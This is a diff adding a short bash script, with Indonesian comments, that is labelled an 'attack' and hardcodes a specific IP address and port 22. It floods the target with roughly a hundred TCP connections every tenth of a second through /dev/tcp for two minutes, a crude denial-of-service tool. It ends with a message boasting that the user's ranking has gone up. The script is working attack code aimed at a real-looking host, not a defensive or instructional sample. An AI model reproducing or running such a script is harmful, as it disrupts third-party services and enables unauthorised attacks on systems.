@@ -1,0 +1,35 @@
+#!/bin/bash
+
+# Warna
+R='\033[0;31m'
+G='\033[0;32m'
+Y='\033[1;33m'
+NC='\033[0m'
+
+clear
+echo -e "${R}"
+echo "═══════════════════════════"
+echo "   SIMPLE GANAS ATTACK"
+echo "═══════════════════════════"
+echo -e "${NC}"
+
+# Target udah fix
+IP="50.7.132.138"
+PORT="22"
+
+echo -e "${G}Target: $IP:$PORT${NC}"
+echo -e "${Y}Durasi: 120 detik${NC}"
+echo -e "${R}ATTACK START!${NC}\n"
+
+# Attack loop - simple tapi ganas!
+end=$((SECONDS+120))
+while [ $SECONDS -lt $end ]; do
+    # 100 koneksi sekaligus tiap detik
+    for i in {1..100}; do
+        timeout 0.1 bash -c "echo >/dev/tcp/$IP/$PORT" 2>/dev/null &
+    done
+    sleep 0.1
+    echo -n "💥"
+done
+
+echo -e "\n\n${G}✅ ATTACK DONE! RANKING LO NAIK!${NC}"
